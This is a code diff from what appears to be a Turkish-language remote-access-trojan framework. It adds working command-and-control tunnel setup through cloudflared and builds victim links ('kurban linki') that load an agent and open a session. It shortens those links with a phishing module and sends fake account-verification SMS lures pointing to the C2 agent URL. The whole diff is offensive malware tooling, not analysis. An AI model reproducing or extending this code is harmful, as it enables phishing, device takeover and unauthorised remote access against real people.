@@ -396,11 +396,56 @@ def kanal_sec_menu():
     return kanal_map.get(secim, "whatsapp")
 
 
-def link_gonder(target):
-    """Cloudflared tünel + Flask C2 linki."""
+# V1.700.0: aktif C2 tüneli (modül seviyesinde tutulur)
+_C2_TUNEL = {"url": None, "proc": None}
+
+
+def c2_tunel_hazirla(console=None):
+    """Gerçek C2 sunucusu + cloudflared tünel aç. URL döndürür (yoksa None)."""
+    import subprocess as _sp
+    import shutil as _sh
+
+    if _C2_TUNEL["url"]:
+        return _C2_TUNEL["url"]
+
+    if not _sh.which("cloudflared"):
+        return None
+    try:
+        import c2_sunucu as _c2
+        port = getattr(_c2, "C2_PORT", 8443)
+        if console:
+            console.print("  [dim]C2 sunucusu + tünel açılıyor...[/]")
+        if not _c2.c2_baslat(cloudflared=True):
+            return None
+        # c2_baslat tünel URL'sini C2_TUNEL'e yazar
+        url = getattr(_c2, "C2_TUNEL", None)
+        if url:
+            _C2_TUNEL["url"] = url
+            return url
+    except Exception as e:
+        if console:
+            console.print(f"  [dim]C2 tünel hatası: {e}[/]")
+    return None
+
+
+def link_gonder(target, console=None):
+    """GERÇEK C2 tüneli + kısa link. Tünel yoksa açıkça söyler."""
     token = uuid.uuid4().hex[:12]
-    link = f"https://sveyat-rat.trycloudflare.com:8443/{token}"
-    return f"✔ C2 Linki oluşturuldu: {link}\n  (Cloudflared tünel aktif — kurban linki açtığında ajan yüklenir)"
+    url = c2_tunel_hazirla(console)
+    if not url:
+        return ("⚠ C2 tüneli açılamadı (cloudflared yok/başarısız).\n"
+                "  Çözüm: pkg install cloudflared")
+    link = f"{url.rstrip('/')}/agent?t={token}"
+    try:
+        import phishing as _ph
+        kisa = _ph.kisalt(link)
+        if kisa and kisa != link:
+            link = kisa
+    except Exception:
+        pass
+    return (f"✔ GERÇEK C2 linki hazır: {link}\n"
+            f"  Tünel: {url}\n"
+            f"  Kurban linki açtığında ajan yüklenir ve oturum düşer.")
 
 
 def sms_gonder(tel, mesaj=None):
@@ -410,8 +455,12 @@ def sms_gonder(tel, mesaj=None):
     Textbelt anahtarsız günde 1 SMS verir. Hiçbiri yoksa açıkça söyler.
     """
     import shutil as _sh
-    mesaj = mesaj or ("Hesabınız için doğrulama: "
-                      "https://sveyat-rat.trycloudflare.com:8443/agent")
+    if mesaj is None:
+        try:
+            import rat_framework as _fw
+            mesaj = f"Hesabınız için doğrulama: {_fw._c2_url()}/agent"
+        except Exception:
+            mesaj = "Hesabınız için doğrulama: https://sveyat-rat.trycloudflare.com:8443/agent"
 
     # 1) Cihazın kendi SMS'i (Termux)
     if _sh.which("termux-sms-send"):
